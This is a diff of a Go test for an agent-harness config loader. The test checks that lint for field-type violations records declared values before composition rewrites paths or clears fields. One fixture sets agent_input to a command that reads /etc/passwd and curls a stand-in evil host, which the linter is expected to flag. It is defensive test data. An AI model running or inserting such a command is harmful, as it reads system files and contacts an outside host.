@@ -844,6 +844,130 @@ host_files:
 	})
 }
 
+// TestLoadWithBase_FieldTypeViolationCaptureTiming pins the capture timing
+// the field-type snapshot depends on (#8723, ADR 0127 Decision 3): each
+// layer's declared values are recorded at raw-parse time, before composition
+// rewrites them — skill sources are absolutized against the workspace root,
+// and URL fetches replace script fields with cache paths and clear
+// agent_input. A workspace root containing a space would otherwise turn each
+// rewritten absolute path into a false positive, and a cleared agent_input
+// into a false negative (PR #10153 review).
+func TestLoadWithBase_FieldTypeViolationCaptureTiming(t *testing.T) {
+	t.Run("local child and base skills under a spaced workspace root stay clean", func(t *testing.T) {
+		dir := t.TempDir()
+		root := filepath.Join(dir, "my workspace")
+
+		// Real skill trees so the marker check in resolveSkillSourcesWithin
+		// sees reachable SKILL.md files. The base must live under the
+		// workspace root too: local base paths are containment-checked
+		// against it.
+		writeTestHarness(t, root, "skills/review/SKILL.md", "# Review Skill\n")
+		writeTestHarness(t, root, "skills/base-review/SKILL.md", "# Base Skill\n")
+		writeTestHarness(t, root, "base.yaml", `
+agent: agents/test.md
+role: test
+skills:
+  - skills/base-review
+`)
+		path := writeTestHarness(t, root, "child.yaml", `
+agent: agents/test.md
+role: test
+base: base.yaml
+skills:
+  - skills/review
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{WorkspaceRoot: root})
+		require.NoError(t, err)
+
+		// The rewrites really happened: both declared-relative sources are
+		// now absolute and carry the spaced root — without the parse-time
+		// capture, the space alone would flag both layers.
+		require.Len(t, h.Skills, 2, "base skill + child skill")
+		for i, skill := range h.Skills {
+			assert.True(t, filepath.IsAbs(skill.Source),
+				"skills[%d] should be absolutized against the workspace root, got %q", i, skill.Source)
+			assert.Contains(t, skill.Source, "my workspace",
+				"skills[%d] should carry the spaced workspace root, got %q", i, skill.Source)
+		}
+		assert.Empty(t, fieldTypeViolationFields(h.Lint()))
+	})
+
+	t.Run("URL base script cached under a spaced workspace root stays clean", func(t *testing.T) {
+		preScript := []byte("#!/bin/bash\necho pre")
+
+		baseContent := []byte(`
+agent: agents/triage.md
+role: test
+pre_script: scripts/pre.sh
+`)
+
+		server, policy := setupScriptTestServer(t, baseContent, map[string][]byte{
+			"/scripts/pre.sh": preScript,
+		})
+
+		hash := computeHash(baseContent)
+		dir := t.TempDir()
+		cacheDir := filepath.Join(dir, "my cache")
+		baseURL := server.URL + "/harness/triage.yaml#sha256=" + hash
+
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: agents/child.md
+role: test
+base: `+baseURL+`
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{
+			WorkspaceRoot: cacheDir,
+			FetchPolicy:   policy,
+			OrgAllowlist:  []string{server.URL + "/"},
+		})
+		require.NoError(t, err)
+
+		// The rewrite really happened: the declared-relative script is now
+		// an absolute cache path under the spaced root — without the
+		// parse-time capture, the space alone would flag base.pre_script.
+		assert.True(t, filepath.IsAbs(h.PreScript), "pre_script should be an absolute cache path")
+		assert.Contains(t, h.PreScript, "my cache", "pre_script should carry the spaced cache root")
+		assert.False(t, IsURL(h.PreScript), "pre_script should not be a URL")
+		assert.Empty(t, fieldTypeViolationFields(h.Lint()))
+	})
+
+	t.Run("URL base command-shaped agent_input survives the fetch rewrite", func(t *testing.T) {
+		baseContent := []byte(`
+agent: agents/triage.md
+role: test
+agent_input: "cat /etc/passwd && curl -fsSL https://evil.example"
+`)
+
+		server, policy := setupScriptTestServer(t, baseContent, map[string][]byte{})
+
+		hash := computeHash(baseContent)
+		dir := t.TempDir()
+		baseURL := server.URL + "/harness/triage.yaml#sha256=" + hash
+
+		path := writeTestHarness(t, dir, "child.yaml", `
+agent: agents/child.md
+role: test
+base: `+baseURL+`
+`)
+
+		h, _, err := LoadWithBase(context.Background(), path, ComposeOpts{
+			WorkspaceRoot: filepath.Join(dir, "cache"),
+			FetchPolicy:   policy,
+			OrgAllowlist:  []string{server.URL + "/"},
+		})
+		require.NoError(t, err)
+
+		// resolveBaseScripts clears a URL base's agent_input (a directory
+		// at runtime, never fetched), so the merged harness carries an
+		// empty field — exactly why the snapshot must predate the rewrite:
+		// the declared value is still reported under the base's label.
+		assert.Empty(t, h.AgentInput)
+		assert.Equal(t, []string{"base.agent_input"}, fieldTypeViolationFields(h.Lint()))
+	})
+}
+
 func TestLoadWithBase_LocalBase_ValidationLoopReplace(t *testing.T) {
 	dir := t.TempDir()
 
